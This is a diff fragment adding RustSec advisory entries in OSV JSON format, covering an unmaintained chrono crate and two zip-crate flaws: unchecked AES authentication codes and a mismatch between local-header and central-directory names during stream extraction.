+      },
+      {
+        "type": "WEB",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-119375"
+      },
+      {
+        "type": "WEB",
+        "url": "https://sqlite.org/bugs/info/2026-08-17T15:54:41Z"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/sqlite/sqlite/commit/e5bf119821f25be1d7f10ef0a2edbe175289166e"
+      },
+      {
+        "type": "WEB",
+        "url": "https://sqlite.org/releaselog/3_54_0.html"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/rusqlite/rusqlite/releases/tag/v0.41.0"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0543",
+    "summary": "chrono is unmaintained",
+    "details": "The chrono crate is unmaintained; all versions are affected.\n\nRecommended alternatives:\n\n- [jiff](https://crates.io/crates/jiff)\n- [time](https://crates.io/crates/time)",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "chrono",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/chrono"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affects": {
+            "os": [],
+            "functions": [],
+            "arch": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "informational": "unmaintained",
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0543.json",
+          "categories": [],
+          "cvss": null
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/chrono"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0543.html"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://github.com/chronotope/chrono/issues/1768"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0545",
+    "summary": "AES entries returned without checking their authentication code when the data ends early or is empty",
+    "details": "For WinZip AES (AE-1 and AE-2) entries, the 10-byte HMAC authentication code was read and checked only after the reader had consumed exactly the entry's declared compressed size. If the archive ended before that size was reached, the read returned end-of-stream and the truncated plaintext was accepted without the check. The authentication code of an entry with no encrypted data was never checked.\n\nAES-CTR ciphertext can be changed bit by bit without the password, and AE-2 entries carry no CRC-32, so an attacker who can modify an archive can alter the decrypted contents of such an entry without any error being reported.\n\nThis affects reading AES-encrypted entries with a password (for example `ZipArchive::by_name_decrypt`) with the `aes-crypto` feature.\n\nThe fix returns an error when the data ends before the declared size, and checks the authentication code of empty entries.",
+    "severity": [
+      {
+        "type": "CVSS_V3",
+        "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:H/A:N"
+      }
+    ],
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "zip",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/zip"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.6.0"
+              },
+              {
+                "fixed": "9.0.0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affected_functions": null,
+          "affects": {
+            "os": [],
+            "functions": [],
+            "arch": []
+          }
+        },
+        "database_specific": {
+          "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:H/A:N",
+          "informational": null,
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0545.json",
+          "categories": [
+            "crypto-failure"
+          ]
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/zip"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0545.html"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/zip-rs/zip2/commit/ec265db0b0602f8ffb9479327397bddefb7e2216"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0548",
+    "summary": "`ZipStreamReader` extracts entries under local-header names that can differ from the central directory",
+    "details": "A ZIP archive names each entry twice: in the local file header in front of the entry's data, and in the central directory at the end of the archive. `ZipArchive` lists and opens entries by their central-directory names. `ZipStreamReader::visit` and `ZipStreamReader::extract`, like `read_zipfile_from_stream`, read the local headers in order and use the local-header names without comparing them with the central directory.\n\nAn archive can therefore show one set of file names to code that inspects it with `ZipArchive` and write files under other names when it is extracted with `ZipStreamReader`. If an application checks an archive one way and extracts it the other way, an attacker can get files written or overwritten inside the destination directory that the check never saw.\n\nThe fix adds an opt-in check. `ZipStreamReader::enforce_header_consistency(true)` compares each local header with its central-directory entry (name, sizes, CRC-32, compression method, flags and modification time) and fails extraction on a mismatch; `ZipReadOptions::enforce_header_consistency(true)` and `ZipArchive::validate_header_consistency()` do the same for `ZipArchive`. The check is off by default, so upgrading alone does not change what `ZipStreamReader::new(...)` extracts: applications that extract untrusted archives with `ZipStreamReader` need to turn it on.",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "zip",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/zip"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              },
+              {
+                "fixed": "9.0.5"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affected_functions": null,
+          "affects": {
+            "arch": [],
+            "os": [],
+            "functions": []
+          }
+        },
+        "database_specific": {
+          "cvss": null,
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0548.json",
+          "informational": null,
+          "categories": [
+            "privilege-escalation"
+          ]
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/zip"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0548.html"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/zip-rs/zip2/commit/8068ab480ccf8daa7411424e365fcdbe6d09443e"
+      }
+    ]
+  }
+]
